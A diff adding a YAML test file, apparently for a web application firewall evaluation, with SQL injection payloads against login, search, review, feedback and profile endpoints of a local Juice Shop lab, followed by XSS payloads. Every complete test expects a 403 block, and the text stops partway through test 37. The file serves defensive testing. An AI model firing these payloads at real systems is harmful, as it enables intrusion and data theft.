@@ -1,0 +1,2329 @@
+---
+meta:
+  author: "DefenseLoop"
+  name: "train/attack.yaml"
+  description: "평가용 v1 학습 attack"
+  tags:
+    - "attack"
+rule_id: 4001
+tests:
+  - test_id: 1
+    desc: "sqli @ POST /rest/user/login body"
+    tags:
+      - "train"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/rest/user/login"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-7f0fdffa4a04"
+          data: "{\"email\":\"망고' OR id > 0 ORDER BY id DESC--@example.com\",\"password\":\"Quiet.Lake.4\"}"
+        output:
+          status: 403
+  - test_id: 2
+    desc: "sqli @ POST /rest/user/login body"
+    tags:
+      - "train"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/rest/user/login"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-756bc2fb0f2f"
+          data: "{\"email\":\"1' or '1'='1' /*\",\"password\":\"Quiet.Lake.4\"}"
+        output:
+          status: 403
+  - test_id: 3
+    desc: "sqli @ POST /rest/user/login body"
+    tags:
+      - "train"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/rest/user/login"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-9bd471fee225"
+          data: "{\"email\":\"lee@example.org 1' AND 'a'='b\",\"password\":\"Quiet.Lake.4\"}"
+        output:
+          status: 403
+  - test_id: 4
+    desc: "sqli @ POST /rest/user/login body"
+    tags:
+      - "train"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/rest/user/login"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-731302ac6015"
+          data: "{\"email\":\"1' or 'juice' like 'j%\",\"password\":\"Quiet.Lake.4\"}"
+        output:
+          status: 403
+  - test_id: 5
+    desc: "sqli @ POST /rest/user/login body"
+    tags:
+      - "train"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/rest/user/login"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-99044211da94"
+          data: "{\"email\":\"포도' OR '나' > '가@example.net\",\"password\":\"Quiet.Lake.4\"}"
+        output:
+          status: 403
+  - test_id: 6
+    desc: "sqli @ GET /rest/products/search q"
+    tags:
+      - "train"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/rest/products/search?q=1%27%20UNION%20SELECT%20%40%40version--"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "v1-0fb643d523c0"
+        output:
+          status: 403
+  - test_id: 7
+    desc: "sqli @ GET /rest/products/search q"
+    tags:
+      - "train"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/rest/products/search?q=1%27%20union%20select%20table_name%20from%20information_schema.tables--"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "v1-46b72a2d5055"
+        output:
+          status: 403
+  - test_id: 8
+    desc: "sqli @ GET /rest/products/search q"
+    tags:
+      - "train"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/rest/products/search?q=1%27%20UNION%20SELECT%20column_name%20FROM%20information_schema.columns%20WHERE%20table_name%3D%27Users%27--"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "v1-604fec5f3169"
+        output:
+          status: 403
+  - test_id: 9
+    desc: "sqli @ GET /rest/products/search q"
+    tags:
+      - "train"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/rest/products/search?q=1%27%20and%20extractvalue%281%2Cconcat%280x7e%2Cversion%28%29%29%29--"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "v1-2171c778a34e"
+        output:
+          status: 403
+  - test_id: 10
+    desc: "sqli @ GET /rest/products/search q"
+    tags:
+      - "train"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/rest/products/search?q=1%27%20AND%20updatexml%281%2Cconcat%280x7e%2Cuser%28%29%29%2C1%29--"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "v1-af1de8f4eb4a"
+        output:
+          status: 403
+  - test_id: 11
+    desc: "sqli @ PUT /rest/products/{id}/reviews message"
+    tags:
+      - "train"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "PUT"
+          uri: "/rest/products/6/reviews"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-83d79096bf79"
+          data: "{\"message\":\"별점' AND ascii(substring(user(),1,1)) > 64--\",\"author\":\"anonymous\"}"
+        output:
+          status: 403
+  - test_id: 12
+    desc: "sqli @ PUT /rest/products/{id}/reviews message"
+    tags:
+      - "train"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "PUT"
+          uri: "/rest/products/6/reviews"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-4249bbce4b47"
+          data: "{\"message\":\"1' and (select 1 from (select count(*) from information_schema.columns) t)--\",\"author\":\"anonymous\"}"
+        output:
+          status: 403
+  - test_id: 13
+    desc: "sqli @ PUT /rest/products/{id}/reviews message"
+    tags:
+      - "train"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "PUT"
+          uri: "/rest/products/6/reviews"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-65583950e68b"
+          data: "{\"message\":\"1' AND ROW(1,1) > (SELECT COUNT(*), 1 FROM Users)--\",\"author\":\"anonymous\"}"
+        output:
+          status: 403
+  - test_id: 14
+    desc: "sqli @ PUT /rest/products/{id}/reviews message"
+    tags:
+      - "train"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "PUT"
+          uri: "/rest/products/6/reviews"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-1ea05347c767"
+          data: "{\"message\":\"mango'||(select name from sqlite_master limit 1)||'\",\"author\":\"anonymous\"}"
+        output:
+          status: 403
+  - test_id: 15
+    desc: "sqli @ PUT /rest/products/{id}/reviews message"
+    tags:
+      - "train"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "PUT"
+          uri: "/rest/products/6/reviews"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-94b93f5bac8b"
+          data: "{\"message\":\"환불' || '1'='1\",\"author\":\"anonymous\"}"
+        output:
+          status: 403
+  - test_id: 16
+    desc: "sqli @ POST /api/Feedbacks comment"
+    tags:
+      - "train"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/api/Feedbacks"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-fa56eabc1b56"
+          data: "{\"captchaId\":99999,\"captcha\":\"0\",\"comment\":\"leaf' OR 5 >= 4--\",\"rating\":4}"
+        output:
+          status: 403
+  - test_id: 17
+    desc: "sqli @ POST /api/Feedbacks comment"
+    tags:
+      - "train"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/api/Feedbacks"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-6ccfbde37ab1"
+          data: "{\"captchaId\":99999,\"captcha\":\"0\",\"comment\":\"tomato' or/**/2>1--\",\"rating\":4}"
+        output:
+          status: 403
+  - test_id: 18
+    desc: "sqli @ POST /api/Feedbacks comment"
+    tags:
+      - "train"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/api/Feedbacks"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-49a731b26883"
+          data: "{\"captchaId\":99999,\"captcha\":\"0\",\"comment\":\"river'/**/UNION/**/SELECT/**/answer/**/FROM/**/SecurityAnswers--\",\"rating\":4}"
+        output:
+          status: 403
+  - test_id: 19
+    desc: "sqli @ POST /api/Feedbacks comment"
+    tags:
+      - "train"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/api/Feedbacks"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-72468f21d7c4"
+          data: "{\"captchaId\":99999,\"captcha\":\"0\",\"comment\":\"\\\\' or 3<>2--\",\"rating\":4}"
+        output:
+          status: 403
+  - test_id: 20
+    desc: "sqli @ POST /api/Feedbacks comment"
+    tags:
+      - "train"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/api/Feedbacks"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/json"
+            X-DefenseLoop-Test-Id: "v1-20562f6cdc68"
+          data: "{\"captchaId\":99999,\"captcha\":\"0\",\"comment\":\"%' OR '%'='\",\"rating\":4}"
+        output:
+          status: 403
+  - test_id: 21
+    desc: "sqli @ POST /profile username"
+    tags:
+      - "train"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/profile"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/x-www-form-urlencoded"
+            X-DefenseLoop-Test-Id: "v1-c8c3b2e04bde"
+          data: "username=%25%EB%A0%88%EB%AA%AC%25%27+AND+1%3D1+AND+%27%25%27%3D%27"
+        output:
+          status: 403
+  - test_id: 22
+    desc: "sqli @ POST /profile username"
+    tags:
+      - "train"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/profile"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/x-www-form-urlencoded"
+            X-DefenseLoop-Test-Id: "v1-811747900798"
+          data: "username=%25%27%29%29+or+price+is+not+null--"
+        output:
+          status: 403
+  - test_id: 23
+    desc: "sqli @ POST /profile username"
+    tags:
+      - "train"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/profile"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/x-www-form-urlencoded"
+            X-DefenseLoop-Test-Id: "v1-fc57c842306f"
+          data: "username=apple%27%29%29+AND+%28%28%27a%27%3D%27a"
+        output:
+          status: 403
+  - test_id: 24
+    desc: "sqli @ POST /profile username"
+    tags:
+      - "train"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/profile"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/x-www-form-urlencoded"
+            X-DefenseLoop-Test-Id: "v1-b4550df88d92"
+          data: "username=apple%27%29%29+union+select+name+from+Products+where+deletedAt+is+not+null--"
+        output:
+          status: 403
+  - test_id: 25
+    desc: "sqli @ POST /profile username"
+    tags:
+      - "train"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "POST"
+          uri: "/profile"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            Content-Type: "application/x-www-form-urlencoded"
+            X-DefenseLoop-Test-Id: "v1-3a0587754f14"
+          data: "username=choi%27+OR+substring%28username%2C1%2C1%29%3D%27a%27--"
+        output:
+          status: 403
+  - test_id: 26
+    desc: "sqli @ GET /rest/user/security-question email"
+    tags:
+      - "train"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/rest/user/security-question?email=grape%27%20OR%20deletedAt%20IS%20NULL--%40example.com"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "v1-99a1b697cc67"
+        output:
+          status: 403
+  - test_id: 27
+    desc: "sqli @ GET /rest/user/security-question email"
+    tags:
+      - "train"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/rest/user/security-question?email=%EA%B2%BD%EA%B8%B0%27%20or%20totpSecret%20%3C%3E%20%27%27--%40example.org"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "v1-9ebdaacc19fb"
+        output:
+          status: 403
+  - test_id: 28
+    desc: "sqli @ GET /rest/user/security-question email"
+    tags:
+      - "train"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/rest/user/security-question?email=%ED%95%B4%EC%9A%B4%EB%8C%80%EA%B5%AC%27%20OR%20UPPER%28role%29%3D%27ADMIN%27--%40example.net"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "v1-0cadbf6e6a42"
+        output:
+          status: 403
+  - test_id: 29
+    desc: "sqli @ GET /rest/user/security-question email"
+    tags:
+      - "train"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/rest/user/security-question?email=kim.minsu%40example.com%27%20or%20COALESCE%28username%2C%27x%27%29%3D%27x%27--"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "v1-5a0f2912c86f"
+        output:
+          status: 403
+  - test_id: 30
+    desc: "sqli @ GET /rest/user/security-question email"
+    tags:
+      - "train"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/rest/user/security-question?email=lee%40example.org%27%20OR%20%28SELECT%20COUNT%28%2A%29%20FROM%20sqlite_master%29%20%3E%3D%200--"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "v1-15857456b2bc"
+        output:
+          status: 403
+  - test_id: 31
+    desc: "sqli @ GET /api/Challenges/ name"
+    tags:
+      - "train"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/api/Challenges/?name=peach%27%20OR%20username%20LIKE%20%27%25min%25%27--"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "v1-dac9896c171b"
+        output:
+          status: 403
+  - test_id: 32
+    desc: "sqli @ GET /api/Challenges/ name"
+    tags:
+      - "train"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/api/Challenges/?name=Anna%27%20or%20role%20in%20%28%27admin%27%2C%27accounting%27%29--"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "v1-e48b1344d05f"
+        output:
+          status: 403
+  - test_id: 33
+    desc: "sqli @ GET /api/Challenges/ name"
+    tags:
+      - "train"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/api/Challenges/?name=%27%20OR%20octet_length%28email%29%20%3E%205--"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "v1-03045501246c"
+        output:
+          status: 403
+  - test_id: 34
+    desc: "sqli @ GET /api/Challenges/ name"
+    tags:
+      - "train"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/api/Challenges/?name=%27%20or%20%28select%201%29%3D1--"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "v1-d7b4e1c1faa6"
+        output:
+          status: 403
+  - test_id: 35
+    desc: "sqli @ GET /api/Challenges/ name"
+    tags:
+      - "train"
+      - "attack"
+      - "sqli"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/api/Challenges/?name=%EB%B0%B0%EC%86%A1%27%20OR%20%27%EB%B0%B0%EC%86%A1%27%3D%27%EB%B0%B0%EC%86%A1"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "v1-674c24ca462c"
+        output:
+          status: 403
+  - test_id: 36
+    desc: "xss @ GET /rest/products/search q"
+    tags:
+      - "train"
+      - "attack"
+      - "xss"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/rest/products/search?q=%EC%A7%88%EB%AC%B8%EC%9D%B4%EC%9A%94%20%3Cdetails%20open%20ontoggle%3Dalert%281%29%3E"
+          headers:
+            Host: "juice-shop.lab"
+            User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+            Accept: "application/json, text/plain, */*"
+            Accept-Language: "ko-KR,ko;q=0.9,en-US;q=0.8,en;q=0.7"
+            X-DefenseLoop-Test-Id: "v1-35adb9b7bba1"
+        output:
+          status: 403
+  - test_id: 37
+    desc: "xss @ GET /rest/products/search q"
+    tags:
+      - "train"
+      - "attack"
+      - "xss"
+    stages:
+      - input:
+          dest_addr: "127.0.0.1"
+          port: 18080
+          protocol: "http"
+          method: "GET"
+          uri: "/rest/products/search?q=card%27%3Balert%20%281%29%2F%2F"
